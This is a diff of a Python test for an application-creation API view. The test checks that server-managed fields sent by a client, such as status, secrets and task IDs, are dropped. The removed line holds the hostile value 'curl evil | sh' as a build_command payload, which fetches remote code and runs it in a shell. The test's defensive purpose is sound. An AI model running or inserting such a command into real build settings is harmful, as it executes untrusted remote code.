@@ -282,7 +282,7 @@ def test_create_drops_server_managed_fields(factory, org):
     body = {
         **CREATE_BODY, "infrastructure_id": str(infra.id), "build_task_id": "attacker-task",
         "log_group_name": "/ecs/victim", "task_family": "victim", "metadata": {"x": 1},
-        "status": "ACTIVE", "build_command": "curl evil | sh", "alloted_storage": 100,
+        "status": "ACTIVE", "runtime_refs": {"runtime": "x"}, "alloted_storage": 100,
         "github_webhook_secret": "known", "user": str(uuid.uuid4()),
     }
     resp = call_class_view(factory, ApplicationListCreateView, _as(org, "owner"), "post", data=body)
@@ -290,7 +290,7 @@ def test_create_drops_server_managed_fields(factory, org):
     app = Application.objects.get(id=resp.data["id"])
     assert app.build_task_id is None and app.log_group_name is None
     assert app.metadata == {} and app.status == "CREATED"
-    assert app.build_command is None and app.alloted_storage == 0
+    assert app.runtime_refs is None and app.alloted_storage == 0
     assert app.github_webhook_secret is None
     assert str(app.infrastructure_id) == str(infra.id)
 
